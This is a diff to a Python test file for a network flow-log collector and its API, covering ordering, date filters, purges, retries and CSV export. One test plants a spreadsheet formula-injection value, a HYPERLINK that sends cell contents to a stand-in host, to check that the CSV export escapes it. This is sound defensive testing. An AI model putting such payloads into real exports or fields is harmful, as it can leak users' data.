@@ -299,6 +299,8 @@ def test_list_filters_and_order(client, db, net):
     old = _flow(db, 1, started=datetime(2026, 12, 1))
     new = _flow(db, 1, started=datetime(2026, 12, 10))
     nostart = _flow(db, 1)
+    nostart.ended_at = nostart.sort_at = datetime(2026, 11, 30)
+    db.commit()
     udp = _flow(db, 1, dst="192.168.5.5", port=53, proto="udp", started=datetime(2026, 12, 5))
     assert [r["id"] for r in client.get("/api/flow-logs").json()] == [new.id, udp.id, old.id, nostart.id]
     ids = lambda **p: [r["id"] for r in client.get("/api/flow-logs", params=p).json()]  # noqa: E731
@@ -306,7 +308,7 @@ def test_list_filters_and_order(client, db, net):
     assert ids(dst_port=53) == [udp.id]
     assert ids(protocol="udp") == [udp.id]
     assert ids(since="2026-12-04T00:00:00") == [new.id, udp.id]
-    assert ids(until="2026-12-04T00:00:00") == [old.id]
+    assert ids(until="2026-12-04T00:00:00") == [old.id, nostart.id]
     assert ids(limit=1, offset=1) == [udp.id]
     row = client.get("/api/flow-logs", params={"dst_port": 53}).json()[0]
     assert row["dst_ip"] == "192.168.5.5" and row["bytes_in"] == 20 and row["peer_name"] == "laptop"
@@ -350,3 +352,109 @@ def test_parse_real_kernel_destroy_with_userspace_suffix():
     ev = parse_event(line)
     assert (ev.kind, ev.ct_id, ev.dport) == ("DESTROY", 1298888132, 80)
     assert (ev.packets_out, ev.bytes_out, ev.packets_in, ev.bytes_in) == (6, 326, 4, 574)
+
+
+# ── Final review fixes ───────────────────────────────────────────────────────
+
+def test_review_c1_one_collector_per_process(db, net, monkeypatch, tmp_path):
+    """Two uvicorn servers run the lifespan twice: only one conntrack may run."""
+    _enable(db)
+    witness = tmp_path / "starts"
+    monkeypatch.setattr(fl, "conntrack_cmd", lambda: ["sh", "-c", f"echo x >> {witness}; exec sleep 0.5"])
+    fl.STATUS.update(running=False, last_error=None)
+
+    import threading
+    opts = dict(flush_every=0.05, check_every=0.05, retry_after=0, max_cycles=1)
+    # serve.py runs each uvicorn server (HTTP and HTTPS) in its own thread with its own loop.
+    threads = [threading.Thread(target=lambda: asyncio.run(fl.run_collector(TestingSessionLocal, _leader, **opts)))
+               for _ in range(2)]
+    for t in threads:
+        t.start()
+    for t in threads:
+        t.join(10)
+    assert witness.read_text().count("x") == 1
+
+
+def test_review_c2_purges_while_running_and_while_disabled(db, net, monkeypatch):
+    calls = []
+    monkeypatch.setattr(fl, "_purge", lambda factory, days: calls.append(days))
+    monkeypatch.setattr(fl, "PURGE_EVERY", 0.0)
+    _enable(db)
+    _collect(monkeypatch, ["sh", "-c", "exec sleep 0.6"])
+    assert len(calls) > 1  # not only once at start
+    calls.clear()
+    _enable(db, on=False)
+    _collect(monkeypatch, ["sh", "-c", "exec sleep 0.6"])
+    assert calls  # retention still applies when the feature is off
+
+
+def test_review_i1_failed_batch_is_retried_and_pairs(db, net, monkeypatch):
+    rec = FlowRecorder()
+    rec.add(parse_event(NEW_TCP))
+    real_commit = db.commit
+    state = {"fail": True}
+
+    def flaky():
+        if state.pop("fail", False):
+            raise RuntimeError("database is locked")
+        real_commit()
+    monkeypatch.setattr(db, "commit", flaky)
+    with pytest.raises(RuntimeError):
+        rec.flush(db, Resolver(db))
+    db.rollback()  # what the writer does after a failed batch
+    rec.add(parse_event(DESTROY_TCP))
+    rec.flush(db, Resolver(db))
+    rows = db.query(FlowLog).all()
+    assert len(rows) == 1 and rows[0].started_at is not None and rows[0].bytes_in == 4000
+
+
+def test_review_i2_noisy_stderr_does_not_wedge(db, net, monkeypatch, tmp_path):
+    _enable(db)
+    events = tmp_path / "events.txt"
+    events.write_text(NEW_TCP + "\n" + DESTROY_TCP + "\n")
+    noise = "WARNING: We have hit ENOBUFS! We are losing events.\\n"
+    cmd = ["sh", "-c", f"i=0; while [ $i -lt 4000 ]; do printf '{noise}' >&2; i=$((i+1)); done; cat {events}; exec sleep 0.3"]
+
+    async def run():
+        monkeypatch.setattr(fl, "conntrack_cmd", lambda: cmd)
+        await asyncio.wait_for(fl.run_collector(TestingSessionLocal, _leader, flush_every=0.05, check_every=0.05,
+                                                retry_after=0, max_cycles=1), timeout=10)
+    asyncio.run(run())
+    db.expire_all()
+    assert db.query(FlowLog).count() == 1
+    assert "ENOBUFS" in (fl.STATUS["last_error"] or "")
+
+
+def test_review_i2_conntrack_gets_a_big_buffer():
+    cmd = fl.conntrack_cmd()
+    assert "-b" in cmd and int(cmd[cmd.index("-b") + 1]) >= 4 * 1024 * 1024
+
+
+def test_review_i3_destroy_after_restart_closes_the_open_row(db, net):
+    _record(db, NEW_TCP)          # collector before the restart
+    _record(db, DESTROY_TCP)      # a fresh recorder after it
+    rows = db.query(FlowLog).all()
+    assert len(rows) == 1 and rows[0].ended_at is not None and rows[0].started_at is not None
+
+
+def test_review_i3_reused_ct_id_with_another_tuple_is_not_merged(db, net):
+    _record(db, NEW_TCP)
+    _record(db, DESTROY_TCP.replace("dport=22", "dport=80").replace("sport=22", "sport=80"))
+    assert db.query(FlowLog).count() == 2
+
+
+def test_review_i4_csv_formula_injection(client, db, net):
+    _flow(db, 1, started=datetime(2026, 12, 1), peer_name='=HYPERLINK("http://x/?"&A1,"x")')
+    _as(client, _superadmin(db))
+    body = client.get("/api/flow-logs/export.csv").text
+    assert "'=HYPERLINK" in body
+
+
+def test_review_i6_date_filters_keep_startless_rows(client, db, net):
+    _as(client, _superadmin(db))
+    row = FlowLog(org_id=1, protocol="tcp", src_ip="10.8.0.2", dst_ip="1.1.1.1", ended_at=datetime(2026, 12, 5))
+    db.add(row)
+    db.commit()
+    ids = [r["id"] for r in client.get("/api/flow-logs", params={"since": "2026-12-04T00:00:00",
+                                                                  "until": "2026-12-06T00:00:00"}).json()]
+    assert ids == [row.id]
